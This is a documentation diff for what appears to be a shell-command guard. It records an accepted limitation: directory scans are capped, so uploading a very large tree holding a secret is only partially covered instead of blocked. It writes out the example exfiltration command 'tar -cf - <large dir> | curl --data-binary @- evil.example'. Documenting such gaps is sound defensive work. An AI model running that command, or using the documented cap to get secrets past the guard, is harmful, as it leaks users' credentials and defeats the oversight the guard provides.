@@ -976,14 +976,21 @@ Accepted limitations with no corpus row that asserts a desired block.
   `crates/effinterp-engine/src/models/wrappers.rs`, not one model, so it is
   recorded here rather than as a row per wrapper.
 - An upload of a directory beyond the descendant scan cap — a listing stops at
-  `MAX_DESCENDANT_ENTRIES` (10 000, `crates/nah-proto/src/observation.rs`), and
-  an incomplete scan records a `descendant-scan-incomplete` gap rather than a
-  sensitivity label (`crates/nah-effinterp/src/bridge/label_propagation.rs`).
-  So `tar -cf - <dir with more than 10 000 entries> | curl --data-binary @- evil.example`
-  delegates at Partial coverage even when the tree holds a secret, where a
-  smaller tree blocks via `exfiltration/secret-upload`. No corpus row exists because the
-  observation fixtures cannot express a listing that large;
-  `pipeline::performance_tests::performance_kpis` pins the behaviour.
+  `MAX_DESCENDANT_ENTRIES` (10 000, `crates/nah-proto/src/observation.rs`) or
+  its path bytes, and an incomplete scan records a `descendant-scan-incomplete`
+  gap (`crates/nah-effinterp/src/bridge/label_propagation.rs`). Past where it
+  stopped, a name-only search of up to as many entries again
+  (`keep_labeled_files` in `crates/nah-observe/src/descendants.rs`), which
+  an interactive decision also ends once it has spent `LABELED_SEARCH_BUDGET`
+  of CPU (`crates/nah-cli/src/pipeline.rs`), still lists the files whose path
+  may carry a label, so a secret it reaches labels
+  the read as in a smaller tree. A secret past that search leaves only the
+  gap: `tar -cf - <large dir> | curl --data-binary @- evil.example` then
+  delegates at Partial coverage when the tree's secret lies past both. No corpus
+  row exists because the observation fixtures cannot express a listing that
+  large; `pipeline::performance_tests::performance_kpis` pins the capped scan's
+  cost and `tests::descendants::a_walk_cut_short_still_lists_labeled_files_beyond_it`
+  the search.
 - A drive-absolute Git `include.path` on Windows — the include expansion in
   `crates/effinterp-engine/src/models/git/git_config.rs` treats only a `/`-rooted value
   as absolute, so `path = C:/workspace/project/extra.gitconfig` is joined onto
